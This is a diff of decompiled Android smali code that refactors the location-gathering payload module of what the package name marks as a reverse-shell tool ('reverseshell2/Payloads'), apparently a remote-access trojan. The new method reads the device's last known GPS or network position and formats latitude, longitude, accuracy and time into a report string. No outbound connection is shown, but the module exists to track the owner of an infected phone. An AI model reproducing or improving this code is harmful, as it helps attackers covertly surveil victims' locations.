@@ -4,494 +4,278 @@
 
 
 # instance fields
-.field activity:Landroid/app/Activity;
-
-.field context:Landroid/content/Context;
-
-.field isGPSEnabled:Z
-
-.field isNetworkEnabled:Z
-
-.field latitude:Ljava/lang/Double;
-
-.field location:Landroid/location/Location;
-
-.field longitude:Ljava/lang/Double;
-
-.field mLocationManager:Landroid/location/LocationManager;
+.field private final context:Landroid/content/Context;
 
 
 # direct methods
-.method public constructor <init>(Landroid/content/Context;Landroid/app/Activity;)V
-    .locals 1
-    .param p1, "context"    # Landroid/content/Context;
-    .param p2, "activity"    # Landroid/app/Activity;
+.method public constructor <init>(Landroid/content/Context;)V
+    .locals 0
 
-    .line 28
+    .line 15
     invoke-direct {p0}, Ljava/lang/Object;-><init>()V
 
-    .line 21
-    const/4 v0, 0x0
-
-    iput-boolean v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->isGPSEnabled:Z
-
-    .line 22
-    iput-boolean v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->isNetworkEnabled:Z
-
-    .line 29
+    .line 16
     iput-object p1, p0, Lcom/example/reverseshell2/Payloads/locationManager;->context:Landroid/content/Context;
 
-    .line 30
-    iput-object p2, p0, Lcom/example/reverseshell2/Payloads/locationManager;->activity:Landroid/app/Activity;
-
-    .line 31
     return-void
 .end method
 
 
 # virtual methods
-.method public getGPSLocation()V
-    .locals 2
+.method public getLocation()Ljava/lang/String;
+    .locals 8
 
-    .line 66
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->activity:Landroid/app/Activity;
+    .line 20
+    const-string v0, "network"
 
-    new-instance v1, Lcom/example/reverseshell2/Payloads/locationManager$2;
-
-    invoke-direct {v1, p0}, Lcom/example/reverseshell2/Payloads/locationManager$2;-><init>(Lcom/example/reverseshell2/Payloads/locationManager;)V
-
-    invoke-virtual {v0, v1}, Landroid/app/Activity;->runOnUiThread(Ljava/lang/Runnable;)V
-
-    .line 86
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->mLocationManager:Landroid/location/LocationManager;
-
-    if-eqz v0, :cond_0
-
-    .line 87
     const-string v1, "gps"
 
-    invoke-virtual {v0, v1}, Landroid/location/LocationManager;->getLastKnownLocation(Ljava/lang/String;)Landroid/location/Location;
+    const-string v2, "\n"
 
-    move-result-object v0
+    new-instance v3, Ljava/lang/StringBuilder;
 
-    iput-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->location:Landroid/location/Location;
+    invoke-direct {v3}, Ljava/lang/StringBuilder;-><init>()V
 
-    .line 89
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->location:Landroid/location/Location;
+    .line 22
+    :try_start_0
+    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->context:Landroid/content/Context;
 
-    if-eqz v0, :cond_0
+    const-string v5, "android.permission.ACCESS_FINE_LOCATION"
 
-    .line 90
-    invoke-virtual {v0}, Landroid/location/Location;->getLatitude()D
+    invoke-static {v4, v5}, Landroidx/core/content/ContextCompat;->checkSelfPermission(Landroid/content/Context;Ljava/lang/String;)I
 
-    move-result-wide v0
-
-    invoke-static {v0, v1}, Ljava/lang/Double;->valueOf(D)Ljava/lang/Double;
-
-    move-result-object v0
-
-    iput-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->latitude:Ljava/lang/Double;
-
-    .line 91
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->location:Landroid/location/Location;
-
-    invoke-virtual {v0}, Landroid/location/Location;->getLongitude()D
-
-    move-result-wide v0
-
-    invoke-static {v0, v1}, Ljava/lang/Double;->valueOf(D)Ljava/lang/Double;
-
-    move-result-object v0
-
-    iput-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->longitude:Ljava/lang/Double;
-
-    .line 95
-    :cond_0
-    return-void
-.end method
-
-.method public getLocation()Ljava/lang/String;
-    .locals 7
-
-    .line 99
-    const-string v0, ""
-
-    .line 100
-    .local v0, "result":Ljava/lang/String;
-    const-string v1, ""
-
-    .line 101
-    .local v1, "lat":Ljava/lang/String;
-    const-string v2, ""
-
-    .line 102
-    .local v2, "lon":Ljava/lang/String;
-    const-string v3, ""
-
-    .line 103
-    .local v3, "whichOne":Ljava/lang/String;
-    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/locationManager;->location_init()V
-
-    .line 105
-    iget-boolean v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->isNetworkEnabled:Z
-
-    const-string v5, "\n"
+    move-result v4
 
     if-eqz v4, :cond_0
 
-    iget-boolean v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->isGPSEnabled:Z
+    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->context:Landroid/content/Context;
+
+    const-string v5, "android.permission.ACCESS_COARSE_LOCATION"
+
+    .line 23
+    invoke-static {v4, v5}, Landroidx/core/content/ContextCompat;->checkSelfPermission(Landroid/content/Context;Ljava/lang/String;)I
+
+    move-result v4
 
     if-eqz v4, :cond_0
 
-    .line 106
-    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/locationManager;->getGPSLocation()V
+    .line 24
+    const-string v0, "Location permission not granted\n"
 
-    .line 107
-    const-string v3, "GPS Location\n"
+    return-object v0
 
-    .line 108
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->latitude:Ljava/lang/Double;
-
-    if-eqz v4, :cond_2
-
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->longitude:Ljava/lang/Double;
-
-    if-eqz v4, :cond_2
-
-    .line 109
-    new-instance v4, Ljava/lang/StringBuilder;
-
-    invoke-direct {v4}, Ljava/lang/StringBuilder;-><init>()V
-
-    iget-object v6, p0, Lcom/example/reverseshell2/Payloads/locationManager;->latitude:Ljava/lang/Double;
-
-    invoke-virtual {v6}, Ljava/lang/Double;->toString()Ljava/lang/String;
-
-    move-result-object v6
-
-    invoke-virtual {v4, v6}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
-
-    move-result-object v1
-
-    .line 110
-    new-instance v4, Ljava/lang/StringBuilder;
-
-    invoke-direct {v4}, Ljava/lang/StringBuilder;-><init>()V
-
-    iget-object v6, p0, Lcom/example/reverseshell2/Payloads/locationManager;->longitude:Ljava/lang/Double;
-
-    invoke-virtual {v6}, Ljava/lang/Double;->toString()Ljava/lang/String;
-
-    move-result-object v6
-
-    invoke-virtual {v4, v6}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
-
-    move-result-object v2
-
-    .line 111
-    const-string v4, "lot3"
-
-    invoke-static {v4, v1}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
-    goto/16 :goto_0
-
-    .line 114
+    .line 26
     :cond_0
-    iget-boolean v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->isGPSEnabled:Z
+    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->context:Landroid/content/Context;
 
-    if-eqz v4, :cond_1
+    const-string v5, "location"
 
-    .line 115
-    invoke-virtual {p0}, Lcom/example/reverseshell2/Payloads/locationManager;->getGPSLocation()V
+    invoke-virtual {v4, v5}, Landroid/content/Context;->getSystemService(Ljava/lang/String;)Ljava/lang/Object;
 
-    .line 116
-    const-string v3, "GPS Location\n"
+    move-result-object v4
 
-    .line 117
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->latitude:Ljava/lang/Double;
+    check-cast v4, Landroid/location/LocationManager;
 
-    if-eqz v4, :cond_2
+    if-nez v4, :cond_1
 
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->longitude:Ljava/lang/Double;
+    .line 28
+    const-string v0, "Location service unavailable\n"
 
-    if-eqz v4, :cond_2
+    return-object v0
 
-    .line 118
-    new-instance v4, Ljava/lang/StringBuilder;
+    .line 30
+    :cond_1
+    invoke-virtual {v4, v1}, Landroid/location/LocationManager;->isProviderEnabled(Ljava/lang/String;)Z
 
-    invoke-direct {v4}, Ljava/lang/StringBuilder;-><init>()V
+    move-result v5
 
-    iget-object v6, p0, Lcom/example/reverseshell2/Payloads/locationManager;->latitude:Ljava/lang/Double;
+    .line 31
+    invoke-virtual {v4, v0}, Landroid/location/LocationManager;->isProviderEnabled(Ljava/lang/String;)Z
 
-    invoke-virtual {v6}, Ljava/lang/Double;->toString()Ljava/lang/String;
+    move-result v6
 
-    move-result-object v6
+    if-eqz v5, :cond_2
 
-    invoke-virtual {v4, v6}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+    .line 35
+    invoke-virtual {v4, v1}, Landroid/location/LocationManager;->getLastKnownLocation(Ljava/lang/String;)Landroid/location/Location;
 
     move-result-object v1
 
-    .line 119
-    new-instance v4, Ljava/lang/StringBuilder;
+    if-eqz v1, :cond_2
 
-    invoke-direct {v4}, Ljava/lang/StringBuilder;-><init>()V
+    .line 38
+    const-string v5, "GPS Location\n"
 
-    iget-object v6, p0, Lcom/example/reverseshell2/Payloads/locationManager;->longitude:Ljava/lang/Double;
-
-    invoke-virtual {v6}, Ljava/lang/Double;->toString()Ljava/lang/String;
-
-    move-result-object v6
-
-    invoke-virtual {v4, v6}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
-
-    move-result-object v2
-
-    .line 120
-    const-string v4, "lot1"
-
-    invoke-static {v4, v1}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
+    invoke-virtual {v3, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
 
     goto :goto_0
 
-    .line 123
-    :cond_1
-    iget-boolean v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->isNetworkEnabled:Z
-
-    if-eqz v4, :cond_2
-
-    .line 124
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->activity:Landroid/app/Activity;
-
-    new-instance v6, Lcom/example/reverseshell2/Payloads/locationManager$3;
-
-    invoke-direct {v6, p0}, Lcom/example/reverseshell2/Payloads/locationManager$3;-><init>(Lcom/example/reverseshell2/Payloads/locationManager;)V
-
-    invoke-virtual {v4, v6}, Landroid/app/Activity;->runOnUiThread(Ljava/lang/Runnable;)V
-
-    .line 130
-    const-string v3, "Network Location\n"
-
-    .line 131
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->latitude:Ljava/lang/Double;
-
-    if-eqz v4, :cond_2
-
-    iget-object v4, p0, Lcom/example/reverseshell2/Payloads/locationManager;->longitude:Ljava/lang/Double;
-
-    if-eqz v4, :cond_2
-
-    .line 132
-    new-instance v4, Ljava/lang/StringBuilder;
-
-    invoke-direct {v4}, Ljava/lang/StringBuilder;-><init>()V
-
-    iget-object v6, p0, Lcom/example/reverseshell2/Payloads/locationManager;->latitude:Ljava/lang/Double;
-
-    invoke-virtual {v6}, Ljava/lang/Double;->toString()Ljava/lang/String;
-
-    move-result-object v6
-
-    invoke-virtual {v4, v6}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
-
-    move-result-object v1
-
-    .line 133
-    new-instance v4, Ljava/lang/StringBuilder;
-
-    invoke-direct {v4}, Ljava/lang/StringBuilder;-><init>()V
-
-    iget-object v6, p0, Lcom/example/reverseshell2/Payloads/locationManager;->longitude:Ljava/lang/Double;
-
-    invoke-virtual {v6}, Ljava/lang/Double;->toString()Ljava/lang/String;
-
-    move-result-object v6
-
-    invoke-virtual {v4, v6}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
-
-    move-result-object v2
-
-    .line 134
-    const-string v4, "lot2"
-
-    invoke-static {v4, v1}, Landroid/util/Log;->d(Ljava/lang/String;Ljava/lang/String;)I
-
-    .line 137
     :cond_2
+    const/4 v1, 0x0
+
     :goto_0
-    invoke-virtual {v1}, Ljava/lang/String;->isEmpty()Z
+    if-eqz v6, :cond_4
 
-    move-result v4
-
-    if-nez v4, :cond_3
-
-    invoke-virtual {v2}, Ljava/lang/String;->isEmpty()Z
-
-    move-result v4
-
-    if-nez v4, :cond_3
-
-    .line 138
-    new-instance v4, Ljava/lang/StringBuilder;
-
-    invoke-direct {v4}, Ljava/lang/StringBuilder;-><init>()V
-
-    invoke-virtual {v4, v3}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    const-string v5, "Latitude is "
-
-    invoke-virtual {v4, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4, v1}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    const-string v5, "Longitude is "
-
-    invoke-virtual {v4, v5}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
-
-    invoke-virtual {v4}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+    .line 42
+    invoke-virtual {v4, v0}, Landroid/location/LocationManager;->getLastKnownLocation(Ljava/lang/String;)Landroid/location/Location;
 
     move-result-object v0
+
+    if-eqz v0, :cond_4
+
+    if-eqz v1, :cond_3
+
+    .line 43
+    invoke-virtual {v0}, Landroid/location/Location;->getTime()J
+
+    move-result-wide v4
+
+    invoke-virtual {v1}, Landroid/location/Location;->getTime()J
+
+    move-result-wide v6
+
+    cmp-long v4, v4, v6
+
+    if-lez v4, :cond_4
+
+    :cond_3
+    const/4 v1, 0x0
+
+    .line 45
+    invoke-virtual {v3, v1}, Ljava/lang/StringBuilder;->setLength(I)V
+
+    .line 46
+    const-string v1, "Network Location\n"
+
+    invoke-virtual {v3, v1}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-object v1, v0
+
+    :cond_4
+    if-eqz v1, :cond_5
+
+    .line 51
+    const-string v0, "Latitude is "
+
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    invoke-virtual {v1}, Landroid/location/Location;->getLatitude()D
+
+    move-result-wide v4
+
+    invoke-virtual {v3, v4, v5}, Ljava/lang/StringBuilder;->append(D)Ljava/lang/StringBuilder;
+
+    invoke-virtual {v3, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    .line 52
+    const-string v0, "Longitude is "
+
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    invoke-virtual {v1}, Landroid/location/Location;->getLongitude()D
+
+    move-result-wide v4
+
+    invoke-virtual {v3, v4, v5}, Ljava/lang/StringBuilder;->append(D)Ljava/lang/StringBuilder;
+
+    invoke-virtual {v3, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    .line 53
+    const-string v0, "Accuracy is "
+
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    invoke-virtual {v1}, Landroid/location/Location;->getAccuracy()F
+
+    move-result v0
+
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(F)Ljava/lang/StringBuilder;
+
+    const-string v0, " meters\n"
+
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    .line 54
+    const-string v0, "Time: "
+
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    new-instance v0, Ljava/util/Date;
+
+    invoke-virtual {v1}, Landroid/location/Location;->getTime()J
+
+    move-result-wide v4
+
+    invoke-direct {v0, v4, v5}, Ljava/util/Date;-><init>(J)V
+
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/Object;)Ljava/lang/StringBuilder;
+
+    invoke-virtual {v3, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
 
     goto :goto_1
 
-    .line 140
-    :cond_3
-    const-string v0, "Not able to get Network Location and GPS is disbled\n"
-
-    .line 142
-    :goto_1
-    return-object v0
-.end method
-
-.method public getNetworkLocation()V
-    .locals 6
-
-    .line 41
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->mLocationManager:Landroid/location/LocationManager;
-
-    new-instance v5, Lcom/example/reverseshell2/Payloads/locationManager$1;
-
-    invoke-direct {v5, p0}, Lcom/example/reverseshell2/Payloads/locationManager$1;-><init>(Lcom/example/reverseshell2/Payloads/locationManager;)V
-
-    const-string v1, "network"
-
-    const-wide/32 v2, 0xea60
-
-    const/high16 v4, 0x41200000    # 10.0f
-
-    invoke-virtual/range {v0 .. v5}, Landroid/location/LocationManager;->requestLocationUpdates(Ljava/lang/String;JFLandroid/location/LocationListener;)V
-
-    .line 55
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->mLocationManager:Landroid/location/LocationManager;
-
-    if-eqz v0, :cond_0
-
     .line 56
-    const-string v1, "network"
+    :cond_5
+    const-string v0, "Not able to get Location, GPS and Network location are disabled or have no fix\n"
 
-    invoke-virtual {v0, v1}, Landroid/location/LocationManager;->getLastKnownLocation(Ljava/lang/String;)Landroid/location/Location;
-
-    move-result-object v0
-
-    iput-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->location:Landroid/location/Location;
-
-    .line 58
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->location:Landroid/location/Location;
-
-    if-eqz v0, :cond_0
-
-    .line 59
-    invoke-virtual {v0}, Landroid/location/Location;->getLatitude()D
-
-    move-result-wide v0
-
-    invoke-static {v0, v1}, Ljava/lang/Double;->valueOf(D)Ljava/lang/Double;
-
-    move-result-object v0
-
-    iput-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->latitude:Ljava/lang/Double;
-
-    .line 60
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->location:Landroid/location/Location;
-
-    invoke-virtual {v0}, Landroid/location/Location;->getLongitude()D
-
-    move-result-wide v0
-
-    invoke-static {v0, v1}, Ljava/lang/Double;->valueOf(D)Ljava/lang/Double;
-
-    move-result-object v0
-
-    iput-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->longitude:Ljava/lang/Double;
+    invoke-virtual {v3, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+    :try_end_0
+    .catch Ljava/lang/SecurityException; {:try_start_0 .. :try_end_0} :catch_1
+    .catch Ljava/lang/Exception; {:try_start_0 .. :try_end_0} :catch_0
 
     .line 63
-    :cond_0
-    return-void
-.end method
-
-.method public location_init()V
-    .locals 2
-
-    .line 34
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->context:Landroid/content/Context;
-
-    const-string v1, "location"
-
-    invoke-virtual {v0, v1}, Landroid/content/Context;->getSystemService(Ljava/lang/String;)Ljava/lang/Object;
+    :goto_1
+    invoke-virtual {v3}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
 
     move-result-object v0
 
-    check-cast v0, Landroid/location/LocationManager;
+    return-object v0
 
-    iput-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->mLocationManager:Landroid/location/LocationManager;
+    :catch_0
+    move-exception v0
 
-    .line 35
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->mLocationManager:Landroid/location/LocationManager;
+    .line 61
+    new-instance v1, Ljava/lang/StringBuilder;
 
-    const-string v1, "gps"
+    const-string v3, "Location error: "
 
-    invoke-virtual {v0, v1}, Landroid/location/LocationManager;->isProviderEnabled(Ljava/lang/String;)Z
+    invoke-direct {v1, v3}, Ljava/lang/StringBuilder;-><init>(Ljava/lang/String;)V
 
-    move-result v0
+    invoke-virtual {v0}, Ljava/lang/Exception;->getMessage()Ljava/lang/String;
 
-    iput-boolean v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->isGPSEnabled:Z
+    move-result-object v0
 
-    .line 36
-    iget-object v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->mLocationManager:Landroid/location/LocationManager;
+    invoke-virtual {v1, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
 
-    const-string v1, "network"
+    invoke-virtual {v1, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
 
-    invoke-virtual {v0, v1}, Landroid/location/LocationManager;->isProviderEnabled(Ljava/lang/String;)Z
+    invoke-virtual {v1}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
 
-    move-result v0
+    move-result-object v0
 
-    iput-boolean v0, p0, Lcom/example/reverseshell2/Payloads/locationManager;->isNetworkEnabled:Z
+    return-object v0
 
-    .line 37
-    return-void
+    :catch_1
+    move-exception v0
+
+    .line 59
+    new-instance v1, Ljava/lang/StringBuilder;
+
+    const-string v3, "Permission denied: "
+
+    invoke-direct {v1, v3}, Ljava/lang/StringBuilder;-><init>(Ljava/lang/String;)V
+
+    invoke-virtual {v0}, Ljava/lang/SecurityException;->getMessage()Ljava/lang/String;
+
+    move-result-object v0
+
+    invoke-virtual {v1, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    invoke-virtual {v1, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    invoke-virtual {v1}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+
+    move-result-object v0
+
+    return-object v0
 .end method
